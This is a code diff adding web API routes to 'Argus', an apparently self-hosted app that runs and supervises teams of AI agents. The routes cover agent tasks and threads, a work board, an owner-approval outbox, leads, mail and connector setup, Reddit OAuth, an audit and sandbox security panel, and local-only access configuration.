+    return {"status": s, "settings": team.settings(), "agents": agents, "schedule_presets": team.SCHEDULE_PRESETS,
+            "tools": sorted(n for n in skills.SKILLS if n not in ("run_shell", "remember", "forget", "update_profile")),
+            "counts": {"pending": len(pending), "runs_today": team.runs_today(), "queued": len(queued),
+                       "leads": len(leads), "open_deals": sum(1 for x in leads if x["status"] in ("replied", "meeting", "proposal")),
+                       "won": sum(1 for x in leads if x["status"] == "won")},
+            "setup": {"company": bool(business.company().get("name")), "email": business.mail_ready(),
+                      "sites": bool(business.monitor_urls()), "connectors": connectors.setup_state()},
+            "uptime": skills.store().get("uptime", {}) or {}, "teams": team.teams(), "limits": limits.status(),
+            "unread": reports.unread(), "icons": team.ICONS,
+            "waiting": sum(1 for t in business.tasks() if t["status"] == "queued" and t.get("not_before"))}
+
+
+@app.get("/api/pulse")
+def pulse():
+    """Cheap poll for the sidebar: approvals waiting and whether the team is working."""
+    s = team.status()
+    return {"pending": sum(1 for i in business.outbox() if i["status"] == "pending"), "running": s["running"],
+            "current": (s["current"] or {}).get("agent"), "unread": sum(reports.unread().values()),
+            "resting": bool(limits.status())}
+
+
+@app.get("/api/team/mates")
+def team_mates():
+    """The sidebar's teammate list: who they are, unread replies, who is working."""
+    s = team.status()
+    unread = reports.unread()
+    running = {t["agent"] for t in business.tasks() if t["status"] == "running"}
+    if s["current"]:
+        running.add(s["current"].get("agent"))
+    names = {t["id"]: t["name"] for t in team.teams()}
+    return [{"id": a["id"], "title": a["title"], "icon": a["icon"], "dept": a["dept"], "team": a["team"],
+             "team_name": names.get(a["team"], ""), "enabled": a["enabled"], "unread": unread.get(a["id"], 0),
+             "working": a["id"] in running} for a in team.roster()]
+
+
+@app.post("/api/team/settings")
+async def team_settings(request: Request):
+    try:
+        return team.save_settings(await request.json())
+    except (ValueError, TypeError) as e:
+        return _bad(e)
+
+
+@app.post("/api/team/agents/{agent_id}")
+async def team_agent(agent_id: str, request: Request):
+    try:
+        return team.save_agent(agent_id, await request.json())
+    except KeyError:
+        return _bad(Exception("no such agent"), 404)
+    except (ValueError, TypeError, business.BusinessError) as e:
+        return _bad(e)
+
+
+@app.post("/api/team/agents/{agent_id}/run")
+async def team_run(agent_id: str, request: Request):
+    body = await request.json()
+    try:
+        agent = team.get_agent(agent_id)
+    except KeyError:
+        return _bad(Exception("no such agent"), 404)
+    typed = str(body.get("task") or "").strip()[:8000]
+    text = typed or f"Do your routine now: {agent['routine']}"
+    try:
+        t = business.queue_task(agent_id, business._clean(text, 8000), source="owner", thread=bool(typed))
+    except business.BusinessError as e:
+        return _bad(e)
+    reports.post(agent_id, "owner", typed or "Run your routine now.", task_id=t["id"])
+    team.kick()  # the daemon picks it up, or a one-off process runs it now
+    return {"ok": True, "task": t["id"]}
+
+
+@app.post("/api/team/agents")
+async def team_agent_create(request: Request):
+    try:
+        return team.create_agent(await request.json())
+    except (ValueError, TypeError, business.BusinessError) as e:
+        return _bad(e)
+
+
+@app.delete("/api/team/agents/{agent_id}")
+def team_agent_delete(agent_id: str):
+    try:
+        team.delete_agent(agent_id)
+    except ValueError as e:
+        return _bad(e)
+    return {"ok": True}
+
+
+@app.get("/api/team/agents/{agent_id}/thread")
+def team_thread(agent_id: str, before: str = ""):
+    try:
+        team.get_agent(agent_id)
+        msgs = reports.thread(agent_id, 60, before)
+    except (KeyError, ValueError):
+        return _bad(Exception("no such agent"), 404)
+    queued = [{"id": t["id"], "status": t["status"], "text": t["text"][:300], "not_before": t.get("not_before")}
+              for t in business.tasks() if t["agent"] == agent_id and t["status"] in ("queued", "running")]
+    pending = [i for i in business.outbox() if i["agent"] == agent_id and i["status"] in ("pending", "working")]
+    return {"messages": msgs, "tasks": queued, "pending": pending, "more": len(msgs) == 60}
+
+
+@app.post("/api/team/agents/{agent_id}/thread")
+async def team_thread_post(agent_id: str, request: Request):
+    body = await request.json()
+    try:
+        team.get_agent(agent_id)
+    except KeyError:
+        return _bad(Exception("no such agent"), 404)
+    text = str(body.get("text") or "").strip()[:8000]
+    if not text:
+        return _bad(ValueError("empty message"))
+    try:
+        t = business.queue_task(agent_id, business._clean(text, 8000), source="owner", thread=True)
+    except business.BusinessError as e:
+        return _bad(e)
+    msg = reports.post(agent_id, "owner", text, task_id=t["id"])
+    reports.mark_read(agent_id)
+    team.kick()
+    return {"ok": True, "message": msg, "task": t["id"]}
+
+
+@app.post("/api/team/agents/{agent_id}/read")
+def team_thread_read(agent_id: str):
+    try:
+        reports.mark_read(agent_id)
+    except ValueError:
+        return _bad(Exception("no such agent"), 404)
+    return {"ok": True}
+
+
+@app.get("/api/teams/templates")
+def teams_templates():
+    return {k: {"name": v["name"], "goal": v["goal"], "icon": v["icon"],
+                "members": [{x: m.get(x) for x in ("title", "dept", "icon", "schedule", "mission", "tools")} for m in v["members"]]}
+            for k, v in team.TEMPLATES.items()}
+
+
+@app.post("/api/teams/design")
+async def teams_design(request: Request):
+    body = await request.json()
+    try:
+        return await asyncio.to_thread(team.design_team, str(body.get("goal") or ""))
+    except (ValueError, business.BusinessError) as e:
+        return _bad(e)
+
+
+@app.post("/api/teams")
+async def teams_create(request: Request):
+    body = await request.json()
+    try:
+        if body.get("template"):
+            tpl = team.TEMPLATES.get(body["template"])
+            if not tpl:
+                return _bad(ValueError("no such template"))
+            return team.create_team(tpl["name"], tpl["goal"], tpl["members"], tpl["icon"])
+        return team.create_team(str(body.get("name") or ""), str(body.get("goal") or ""), body.get("members") or [],
+                                str(body.get("icon") or "users"))
+    except (ValueError, TypeError, business.BusinessError) as e:
+        return _bad(e)
+
+
+@app.delete("/api/teams/{team_id}")
+def teams_delete(team_id: str):
+    try:
+        team.delete_team(team_id)
+    except ValueError as e:
+        return _bad(e)
+    return {"ok": True}
+
+
+@app.post("/api/team/limits/clear")
+def team_limits_clear():
+    limits.clear()
+
+    def upd(q):
+        for t in q.get("items", []):
+            if t["status"] == "queued":
+                t.pop("not_before", None)
+
+    skills.store().update("team_tasks", upd, {})
+    team.kick()
+    return {"ok": True}
+
+
+@app.post("/api/team/start")
+def team_start():
+    return {"ok": True, "pid": team.start_background()}
+
+
+@app.post("/api/team/stop")
+def team_stop():
+    return {"ok": team.stop_background()}
+
+
+@app.post("/api/team/service")
+async def team_service(request: Request):
+    body = await request.json()
+    try:
+        if body.get("install"):
+            team.install_service(keep_awake=bool(body.get("keep_awake", True)))
+        else:
+            team.uninstall_service()
+    except RuntimeError as e:
+        return _bad(e)
+    return {"ok": True, "service": team.service_installed()}
+
+
+RUN_FIELDS = ("id", "agent", "kind", "status", "started", "finished", "model", "tainted", "error", "report", "steps", "outbox", "files")
+
+
+@app.get("/api/team/runs")
+def team_runs(agent: str = "", limit: int = 40, q: str = "", status: str = "", before: str = ""):
+    """One page of the run history (kept forever), newest first. Running runs come first on the first page."""
+    page = reports.page(agent, status, q, before, max(1, min(limit, 100)))
+    items = page["items"]
+    if not before and not q and not status:
+        live = [r for r in team.runs(agent or None, 20) if r.get("status") == "running"]
+        items = live + [r for r in items if r["id"] not in {x["id"] for x in live}]
+    return {"items": [{k: r.get(k) for k in RUN_FIELDS} for r in items], "next": page["next"],
+            "days": reports.day_counts(14) if not before else []}
+
+
+def _first_line(text: str, n: int = 140) -> str:
+    line = next((l.strip(" #*-") for l in (text or "").splitlines() if l.strip(" #*-")), "")
+    return line[:n] + ("…" if len(line) > n else "")
+
+
+def _summary(text: str, n: int = 260) -> str:
+    flat = re.sub(r"[#*_`>]+", "", re.sub(r"\[([^\]]*)\]\([^)]*\)", r"\1", text or ""))
+    flat = " ".join(flat.split())
+    return flat[:n] + ("…" if len(flat) > n else "")
+
+
+@app.get("/api/board")
+def board(project: str = "", q: str = "", limit: int = 60):
+    """The Board: what's queued, being worked on, waiting for you, and finished. Projects are your teams."""
+    agents = {a["id"]: a for a in team.roster()}
+    projects = team.teams()
+    proj_of = lambda agent_id: (agents.get(agent_id) or {}).get("team") or "company"
+    keep = lambda agent_id: not project or proj_of(agent_id) == project
+    words = [w for w in q.lower().split() if w]
+    match = lambda *texts: all(any(w in (t or "").lower() for t in texts) for w in words)
+
+    def who(agent_id: str) -> dict:
+        a = agents.get(agent_id) or {}
+        return {"agent": agent_id, "agent_title": a.get("title") or agent_id, "icon": a.get("icon"), "dept": a.get("dept"),
+                "project": proj_of(agent_id)}
+
+    tasks = {t["id"]: t for t in business.tasks()}
+    todo = [{"id": f"t{t['id']}", "kind": "task", "title": _first_line(t["text"]), "summary": _summary(t["text"], 200),
+             "when": t.get("not_before") or t["created"], "status": "queued", "source": t["source"], **who(t["agent"])}
+            for t in tasks.values() if t["status"] == "queued" and keep(t["agent"]) and match(t["text"])]
+    live = [r for r in team.runs(None, 20) if r.get("status") == "running"]
+    working = [{"id": r["id"], "kind": "run", "title": _first_line((tasks.get(r.get("task_id")) or {}).get("text", "")) or
+                f"{(agents.get(r['agent']) or {}).get('title', r['agent'])}: scheduled run", "summary": "",
+                "when": r["started"], "status": "running", **who(r["agent"])} for r in live if keep(r["agent"])]
+    needs = [{"id": f"o{i['id']}", "kind": "approval", "title": i["title"], "summary": "",
+              "when": i["created"], "status": "pending", "approval_kind": i["kind"], "tainted": i.get("tainted"), **who(i["agent"])}
+             for i in business.outbox() if i["status"] == "pending" and keep(i["agent"]) and match(i["title"])]
+
+    done, before = [], ""
+    while len(done) < limit:  # finished runs, newest first, skipping the ones filtered out
+        page = reports.page("", "", q, before, 100)
+        for r in page["items"]:
+            if r.get("status") in ("running", "skipped") or not keep(r["agent"]):
+                continue
+            task = tasks.get(r.get("task_id")) or {}
+            title = _first_line(task.get("text", "")) or (f"Scheduled run · {(agents.get(r['agent']) or {}).get('schedule', '')}".strip(" ·")
+                                                          if r.get("kind") == "scheduled" else _first_line(r.get("report", "")))
+            done.append({"id": r["id"], "kind": "run", "title": title or "Run", "summary": _summary(r.get("report") or r.get("error") or ""),
+                         "when": r.get("finished") or r["started"], "status": "ok" if r.get("status") == "ok" else "failed",
+                         "files": r.get("files") or [], "drafts": len(r.get("outbox") or []), **who(r["agent"])})
+            if len(done) >= limit:
+                break
+        if not page["next"]:
+            break
+        before = page["next"]
+
+    counts = {}
+    for c in done:
+        counts[c["project"]] = counts.get(c["project"], 0) + 1
+    return {"projects": [{"id": p["id"], "name": p["name"], "goal": p.get("goal", ""), "icon": p.get("icon"),
+                          "done": counts.get(p["id"], 0)} for p in projects],
+            "columns": {"todo": todo[:limit], "working": working, "needs": needs[:limit], "done": done}}
+
+
+@app.get("/api/team/runs/{run_id}")
+def team_run_get(run_id: str):
+    r = reports.get(run_id)
+    return {k: r.get(k) for k in RUN_FIELDS} if r else _bad(Exception("no such run"), 404)
+
+
+@app.get("/api/outbox")
+def outbox_list(status: str = "pending"):
+    items = business.outbox()
+    items = [i for i in items if (i["status"] in ("pending", "working")) == (status == "pending")]
+    return list(reversed(items))[:200]
+
+
+@app.post("/api/outbox/{item_id}/approve")
+async def outbox_approve(item_id: int, request: Request):
+    body = await request.json()
+    try:
+        return await asyncio.to_thread(business.approve, item_id, body.get("edits") or {})
+    except Exception as e:
+        return _bad(e)
+    finally:
+        team.kick()  # the agent's follow-up runs straight away
+
+
+@app.post("/api/outbox/{item_id}/reject")
+async def outbox_reject(item_id: int, request: Request):
+    body = await request.json()
+    try:
+        return business.reject(item_id, str(body.get("note", ""))[:500])
+    except Exception as e:
+        return _bad(e)
+    finally:
+        team.kick()
+
+
+@app.get("/api/leads")
+def leads_list():
+    return {"leads": list(reversed(business.leads())), "statuses": business.LEAD_STATUSES}
+
+
+@app.post("/api/leads")
+async def leads_add(request: Request):
+    try:
+        lead, created = business.add_lead(await request.json(), by="owner", tainted=False)
+    except business.BusinessError as e:
+        return _bad(e)
+    return {**lead, "created_new": created}
+
+
+@app.patch("/api/leads/{lead_id}")
+async def leads_update(lead_id: int, request: Request):
+    try:
+        return business.update_lead(lead_id, await request.json(), by="owner")
+    except (business.BusinessError, ValueError) as e:
+        return _bad(e)
+
+
+@app.delete("/api/leads/{lead_id}")
+def leads_delete(lead_id: int):
+    return {"ok": business.delete_lead(lead_id)}
+
+
+@app.get("/api/company")
+def company_get():
+    return {"company": business.company(), "fields": business.COMPANY_FIELDS, "mail": business.mail_public()}
+
+
+@app.post("/api/company")
+async def company_set(request: Request):
+    try:
+        return business.set_company(await request.json())
+    except business.BusinessError as e:
+        return _bad(e)
+
+
+@app.post("/api/mail")
+async def mail_set(request: Request):
+    try:
+        return business.set_mail(await request.json())
+    except business.BusinessError as e:
+        return _bad(e)
+
+
+@app.post("/api/mail/test")
+async def mail_test():
+    return await asyncio.to_thread(business.test_mail)
+
+
+@app.get("/api/connectors")
+def connectors_get():
+    return connectors.public()
+
+
+@app.post("/api/connectors/{name}")
+async def connectors_set(name: str, request: Request):
+    try:
+        return connectors.save(name, await request.json())
+    except business.BusinessError as e:
+        return _bad(e)
+
+
+@app.post("/api/connectors/{name}/test")
+async def connectors_test(name: str):
+    if name not in connectors.SPEC:
+        return _bad(ValueError("unknown connector"), 404)
+    return await asyncio.to_thread(connectors.test, name)
+
+
+@app.delete("/api/connectors/{name}")
+def connectors_delete(name: str):
+    if name not in connectors.SPEC:
+        return _bad(ValueError("unknown connector"), 404)
+    connectors.remove(name)
+    return {"ok": True}
+
+
+@app.get("/api/oauth/{name}/start")
+def oauth_start(name: str):
+    if name != "reddit":
+        return _bad(ValueError("unknown sign-in"), 404)
+    try:
+        return RedirectResponse(social.reddit_auth_url(oauth_redirect(name)), status_code=303)
+    except business.BusinessError as e:
+        return RedirectResponse(f"/#team?connect=reddit&error={urllib_quote(str(e))}", status_code=303)
+
+
+@app.get("/api/oauth/{name}/callback")
+def oauth_callback(name: str, code: str = "", state: str = "", error: str = ""):
+    if name != "reddit":
+        return _bad(ValueError("unknown sign-in"), 404)
+    try:
+        if error:
+            raise business.BusinessError(f"Reddit said: {error}")
+        who = social.reddit_finish(code, state, oauth_redirect(name))
+        connectors.test("reddit")
+        return _back(f"/#team?connect=reddit&ok={urllib_quote(who)}")
+    except business.BusinessError as e:
+        return _back(f"/#team?connect=reddit&error={urllib_quote(str(e)[:200])}")
+
+
+def _back(url: str) -> HTMLResponse:
+    """Return to the app with a same-site navigation (a redirect would still count as cross-site, so the browser
+    would hold back the session cookie and show the sign-in page)."""
+    import html as _html
+
+    u = _html.escape(url, quote=True)
+    return HTMLResponse(f'<!doctype html><meta charset="utf-8"><meta http-equiv="refresh" content="0;url={u}">'
+                        f'<title>Argus</title><p>Signed in. <a href="{u}">Back to Argus</a></p>')
+
+
+def oauth_redirect(name: str) -> str:
+    return f"{STATE['base']}/api/oauth/{name}/callback"
+
+
+def urllib_quote(s: str) -> str:
+    import urllib.parse
+
+    return urllib.parse.quote(s or "", safe="")
+
+
+@app.get("/api/connectors/{name}/redirect")
+def connectors_redirect(name: str):
+    return {"redirect_uri": oauth_redirect(name)}
+
+
+# --------------------------------------------------------------------------- security panel
+
+@app.get("/api/security")
+def security_status():
+    log = security.AuditLog(st())
+    ok, detail = log.verify()
+    entries = [e for e in log.entries() if e.get("event") in ("tool", "mcp_tool")][-40:]  # outbox decisions are in the Approvals view
+    policy = {**security.DEFAULT_POLICY, **(CFG.get("policy") or {})}
+    return {
+        "sandbox": sandbox.pick_backend(CFG), "docker_context": (sandbox.docker_base(CFG)[2:] or [None])[0],
+        "key_backend": st().key_backend, "audit_ok": ok, "audit_detail": detail, "policy": policy,
+        "taint_escalation": CFG.get("taint_escalation", True),
+        "recent": [{"ts": e["ts"], "tool": e.get("tool", e["event"]), "decision": e.get("decision"),
+                    "approved": e.get("approved"), "tainted": e.get("tainted"), "reason": e.get("reason", "")}
+                   for e in reversed(entries)],
+    }
+
+
+# --------------------------------------------------------------------------- main
+
+def main() -> None:
+    import argparse
+    import sys
+
+    ap = argparse.ArgumentParser(prog="argus-web")
+    ap.add_argument("--port", type=int, default=7860)
+    ap.add_argument("--show-password", action="store_true", help="print the web password and exit")
+    ap.add_argument("--set-password", action="store_true", help="choose your web password here in the terminal, then exit")
+    ap.add_argument("--no-browser", action="store_true")
+    ap.add_argument("--public-url", default=os.environ.get("ARGUS_PUBLIC_URL", ""),
+                    help="the https:// address you reach Argus at through a tunnel or reverse proxy (Tailscale, Caddy, "
+                         "Cloudflare Tunnel). Only that host is accepted, and cookies become Secure.")
+    ap.add_argument("--host", default="127.0.0.1",
+                    help="address to listen on. Keep 127.0.0.1 behind a proxy; anything else needs --public-url")
+    a = ap.parse_args()
+    if a.show_password:
+        print(st().secret("web_password"))
+        return
+    if a.set_password:
+        import getpass
+
+        new = getpass.getpass(f"New Argus password ({MIN_PASSWORD}+ characters): ")
+        if new != getpass.getpass("Type it again: "):
+            sys.exit("argus-web: the two passwords don't match. Nothing changed.")
+        err = save_password(new)
+        if err:
+            sys.exit(f"argus-web: {err}")
+        st().put("web_sessions", {})
+        print("✓ Password saved. Browsers that were signed in need to sign in again.")
+        return
+    try:
+        configure_access(a.port, a.public_url, a.host)
+    except ValueError as e:
+        sys.exit(f"argus-web: {e}")
+    if a.public_url:  # service logs on a server can be read by others: no sign-in links in them
+        link = ""
+        print(f"\n  👁  Argus is running at {STATE['base']} (listening on {a.host}:{a.port})\n\n"
+              f"  Sign in with your password. Show it with: argus-web --show-password\n", flush=True)
+    else:
+        link = magic_link(a.port)
+        first = "" if password_chosen() else "  First time? Open the link and Argus asks you to choose your password.\n"
+        print(f"\n  👁  Argus is running at {STATE['base']}\n\n  One-click sign-in (valid 10 min, single use):\n  {link}\n\n{first}"
+              f"  Or use the password: argus-web --show-password (choose your own: argus-web --set-password)\n", flush=True)
+    if not a.no_browser and sys.platform == "darwin" and not a.public_url:
+        threading.Timer(1.2, lambda: subprocess.run(["open", link], check=False)).start()
+    agentskills.ensure_installed()  # first run: Anthropic's open-source skills, pinned (in the background)
+    uvicorn.run(app, host=a.host, port=a.port, server_header=False, log_level="warning")
+
+
+def configure_access(port: int, public_url: str = "", host: str = "127.0.0.1") -> None:
+    """Who may talk to this server. Local by default; with a public URL, also exactly that https origin."""
+    import urllib.parse
+
+    STATE["hosts"] = {f"127.0.0.1:{port}", f"localhost:{port}"}
+    STATE["origins"] = {f"http://127.0.0.1:{port}", f"http://localhost:{port}"}
+    STATE["base"], STATE["secure"] = f"http://127.0.0.1:{port}", False
+    if public_url:
+        u = urllib.parse.urlsplit(public_url.strip().rstrip("/"))
+        if u.scheme != "https" or not u.hostname or u.path or u.query or u.username:
+            raise ValueError("--public-url must be a plain https:// origin, e.g. https://argus.your-tailnet.ts.net")
+        netloc = u.netloc.lower()
+        STATE["hosts"] = {netloc} | ({f"{u.hostname}:443"} if not u.port else set())
+        STATE["origins"] = {f"https://{netloc}"}
+        STATE["base"], STATE["secure"] = f"https://{netloc}", True
+    elif host not in ("127.0.0.1", "localhost", "::1"):
+        raise ValueError("listening beyond this machine needs --public-url (and HTTPS in front); see docs/REMOTE.md")
+
+
+if __name__ == "__main__":
+    main()
